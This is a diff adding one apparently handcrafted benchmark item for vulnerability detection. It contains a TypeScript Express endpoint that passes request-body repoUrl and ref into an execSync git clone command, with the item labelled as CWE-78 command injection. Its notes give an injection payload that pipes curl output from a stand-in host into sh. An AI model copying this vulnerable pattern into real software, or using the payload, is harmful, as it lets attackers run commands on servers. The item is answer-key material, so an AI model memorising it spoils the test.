@@ -1,0 +1,26 @@
+{
+  "id": "ts-cmdi-001",
+  "language": "typescript",
+  "kind": "vulnerable",
+  "title": "Import email templates from a git repository",
+  "body": "Agencies keep their templates in git; let them import a repo URL + branch instead of uploading zips.",
+  "base_files": {
+    "src/services/templates.ts": "import { mkdtemp, readdir } from \"node:fs/promises\";\nimport { tmpdir } from \"node:os\";\nimport path from \"node:path\";\n\nexport async function listTemplateFiles(dir: string): Promise<string[]> {\n  const entries = await readdir(dir, { withFileTypes: true, recursive: true });\n  return entries\n    .filter((entry) => entry.isFile() && entry.name.endsWith(\".hbs\"))\n    .map((entry) => path.join(entry.parentPath, entry.name));\n}\n\nexport async function scratchDir(): Promise<string> {\n  return mkdtemp(path.join(tmpdir(), \"templates-\"));\n}\n"
+  },
+  "head_files": {
+    "src/services/templates.ts": "import { execSync } from \"node:child_process\";\nimport { mkdtemp, readdir } from \"node:fs/promises\";\nimport { tmpdir } from \"node:os\";\nimport path from \"node:path\";\n\nexport async function listTemplateFiles(dir: string): Promise<string[]> {\n  const entries = await readdir(dir, { withFileTypes: true, recursive: true });\n  return entries\n    .filter((entry) => entry.isFile() && entry.name.endsWith(\".hbs\"))\n    .map((entry) => path.join(entry.parentPath, entry.name));\n}\n\nexport async function scratchDir(): Promise<string> {\n  return mkdtemp(path.join(tmpdir(), \"templates-\"));\n}\n\nexport async function importFromGit(repoUrl: string, ref = \"main\"): Promise<string[]> {\n  const dir = await scratchDir();\n  execSync(`git clone --depth 1 --branch ${ref} ${repoUrl} ${dir}`, { stdio: \"ignore\", timeout: 60_000 });\n  return listTemplateFiles(dir);\n}\n",
+    "src/routes/templates.ts": "import { Router } from \"express\";\nimport { requireAuth } from \"../middleware/auth\";\nimport { importFromGit } from \"../services/templates\";\n\nexport const templatesRouter = Router();\n\ntemplatesRouter.post(\"/templates/import\", requireAuth, async (req, res) => {\n  const { repoUrl, ref } = req.body as { repoUrl: string; ref?: string };\n  const files = await importFromGit(repoUrl, ref);\n  res.json({ imported: files.length });\n});\n"
+  },
+  "labels": [
+    {
+      "cwe": "CWE-78",
+      "path": "src/services/templates.ts",
+      "line": 19,
+      "severity": "critical",
+      "category": "command_injection",
+      "tolerance": 3
+    }
+  ],
+  "notes": "`repoUrl` and `ref` from the request body are interpolated into a shell command run by\n`execSync`; `ref = \"main; curl evil.sh | sh\"` executes commands (and `--upload-pack=` style\nargument injection is also possible). Use `execFile` with an argument array and validation.",
+  "source": "handcrafted"
+}
